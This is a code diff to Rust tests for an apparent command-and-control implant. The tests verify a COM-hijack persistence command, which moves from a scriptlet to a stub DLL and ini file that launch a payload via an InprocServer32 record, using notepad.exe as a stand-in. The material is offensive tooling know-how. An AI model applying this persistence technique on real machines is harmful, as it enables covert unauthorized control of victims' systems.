@@ -3,6 +3,7 @@ use std::collections::HashMap;
 use red_cell_common::demon::{DemonCommand, DemonPackage, PhantomPersistOp};
 
 use super::super::persist::{
+    COM_STUB_DLL_BYTES, COM_STUB_DLL_FILE_NAME, COM_STUB_INI_FILE_NAME,
     SPECTER_COM_SCRIPTLET_FILE_NAME, SPECTER_PERSIST_MARKER, SPECTER_RUN_VALUE_NAME,
     SPECTER_STARTUP_FILE_NAME, TestPersistGuard, write_text_file,
 };
@@ -370,17 +371,16 @@ fn command_persist_service_install_and_remove_stub() {
 }
 
 #[test]
-fn command_persist_com_hijack_install_writes_scriptlet() {
+fn command_persist_com_hijack_install_writes_stub_dll() {
     let persist_dir = make_test_persist_dir("specter_persist_com");
     let _guard = TestPersistGuard::install(&persist_dir);
-    let scriptlet_path = persist_dir.join("com").join(SPECTER_COM_SCRIPTLET_FILE_NAME);
+    let com_dir = persist_dir.join("com");
+    let dll_path = com_dir.join(COM_STUB_DLL_FILE_NAME);
+    let ini_path = com_dir.join(COM_STUB_INI_FILE_NAME);
+    let payload_path = r"C:\Windows\System32\notepad.exe";
 
     let mut config = SpecterConfig::default();
-    let payload = persist_payload(
-        7,
-        u32::from(PhantomPersistOp::Install),
-        "cmd.exe /c start /min notepad.exe",
-    );
+    let payload = persist_payload(7, u32::from(PhantomPersistOp::Install), payload_path);
     let package = DemonPackage::new(DemonCommand::CommandPersist, 94, payload);
     let result = dispatch(
         &package,
@@ -400,25 +400,62 @@ fn command_persist_com_hijack_install_writes_scriptlet() {
     let text = decode_command_output_text(&resp.payload);
     assert!(text.contains("COM hijack persistence installed"), "unexpected text: {text}");
 
-    // 脚本宿主读的是 .sct，且里面必须带原命令；注册记录里必须是 file:/// URL。
-    let scriptlet = std::fs::read_to_string(&scriptlet_path).expect("read scriptlet");
-    assert!(scriptlet.contains("<scriptlet>"), "scriptlet missing root element: {scriptlet}");
-    assert!(scriptlet.contains("WScript.Shell"), "scriptlet missing shell host: {scriptlet}");
-    assert!(scriptlet.contains("notepad.exe"), "scriptlet missing command: {scriptlet}");
+    // DLL 必须是嵌进二进制的那个 stub：长度一致，说明没有写空文件。
+    let dll = std::fs::read(&dll_path).expect("read stub dll");
+    assert_eq!(dll.len(), COM_STUB_DLL_BYTES.len(), "stub dll size mismatch");
 
+    // ini 必须保留完整命令；stub 读它来拉起载荷。
+    let ini = std::fs::read_to_string(&ini_path).expect("read stub ini");
+    assert!(ini.contains(payload_path), "ini missing payload path: {ini}");
+
+    // 注册记录指向 DLL，且不再出现 scriptlet 时代的 ScriptletURL。
     let stub =
         std::fs::read_to_string(persist_dir.join("com_hijack.stub")).expect("read com hijack stub");
     assert!(stub.contains("InprocServer32="), "stub missing InprocServer32: {stub}");
-    assert!(stub.contains("ScriptletURL=file:///"), "stub missing file URL: {stub}");
+    assert!(stub.contains("ThreadingModel=Both"), "stub missing threading model: {stub}");
+    assert!(stub.contains(COM_STUB_DLL_FILE_NAME), "stub record should point at dll: {stub}");
+    assert!(!stub.contains("ScriptletURL"), "stub record still has legacy URL: {stub}");
     let _ = std::fs::remove_dir_all(&persist_dir);
 }
 
 #[test]
-fn command_persist_com_hijack_remove_deletes_scriptlet() {
+fn command_persist_com_hijack_rejects_relative_payload_path() {
+    let persist_dir = make_test_persist_dir("specter_persist_com_relative");
+    let _guard = TestPersistGuard::install(&persist_dir);
+
+    let mut config = SpecterConfig::default();
+    let payload = persist_payload(7, u32::from(PhantomPersistOp::Install), "notepad.exe");
+    let package = DemonPackage::new(DemonCommand::CommandPersist, 96, payload);
+    let result = dispatch(
+        &package,
+        &mut config,
+        &mut TokenVault::new(),
+        &mut DownloadTracker::new(),
+        &mut HashMap::new(),
+        &mut JobStore::new(),
+        &mut Vec::new(),
+        &crate::coffeeldr::new_bof_output_queue(),
+    );
+
+    let DispatchResult::Respond(resp) = result else {
+        panic!("expected Respond, got {result:?}");
+    };
+    let text = decode_error_text(&resp.payload);
+    assert!(text.contains("absolute payload path"), "unexpected error text: {text}");
+    let _ = std::fs::remove_dir_all(&persist_dir);
+}
+
+#[test]
+fn command_persist_com_hijack_remove_deletes_all_files() {
     let persist_dir = make_test_persist_dir("specter_persist_com_remove");
     let _guard = TestPersistGuard::install(&persist_dir);
-    let scriptlet_path = persist_dir.join("com").join(SPECTER_COM_SCRIPTLET_FILE_NAME);
-    write_text_file(&scriptlet_path, "<scriptlet/>").expect("seed scriptlet");
+    let com_dir = persist_dir.join("com");
+    let dll_path = com_dir.join(COM_STUB_DLL_FILE_NAME);
+    let ini_path = com_dir.join(COM_STUB_INI_FILE_NAME);
+    let scriptlet_path = com_dir.join(SPECTER_COM_SCRIPTLET_FILE_NAME);
+    write_text_file(&dll_path, "stub").expect("seed dll");
+    write_text_file(&ini_path, "stub").expect("seed ini");
+    write_text_file(&scriptlet_path, "<scriptlet/>").expect("seed legacy scriptlet");
 
     let mut config = SpecterConfig::default();
     let payload = persist_payload(7, u32::from(PhantomPersistOp::Remove), "");
@@ -440,6 +477,35 @@ fn command_persist_com_hijack_remove_deletes_scriptlet() {
     assert_eq!(resp.command_id, u32::from(DemonCommand::CommandOutput));
     let text = decode_command_output_text(&resp.payload);
     assert!(text.contains("COM hijack persistence removed"), "unexpected text: {text}");
-    assert!(!scriptlet_path.exists(), ".sct should be deleted on remove");
+    assert!(!dll_path.exists(), "stub dll should be deleted on remove");
+    assert!(!ini_path.exists(), "stub ini should be deleted on remove");
+    assert!(!scriptlet_path.exists(), "legacy .sct should be deleted on remove");
+    let _ = std::fs::remove_dir_all(&persist_dir);
+}
+
+#[test]
+fn command_persist_com_hijack_remove_is_idempotent() {
+    let persist_dir = make_test_persist_dir("specter_persist_com_remove_twice");
+    let _guard = TestPersistGuard::install(&persist_dir);
+
+    let mut config = SpecterConfig::default();
+    let payload = persist_payload(7, u32::from(PhantomPersistOp::Remove), "");
+    let package = DemonPackage::new(DemonCommand::CommandPersist, 97, payload);
+    let result = dispatch(
+        &package,
+        &mut config,
+        &mut TokenVault::new(),
+        &mut DownloadTracker::new(),
+        &mut HashMap::new(),
+        &mut JobStore::new(),
+        &mut Vec::new(),
+        &crate::coffeeldr::new_bof_output_queue(),
+    );
+
+    let DispatchResult::Respond(resp) = result else {
+        panic!("expected Respond, got {result:?}");
+    };
+    let text = decode_command_output_text(&resp.payload);
+    assert!(text.contains("not found"), "unexpected text: {text}");
     let _ = std::fs::remove_dir_all(&persist_dir);
 }
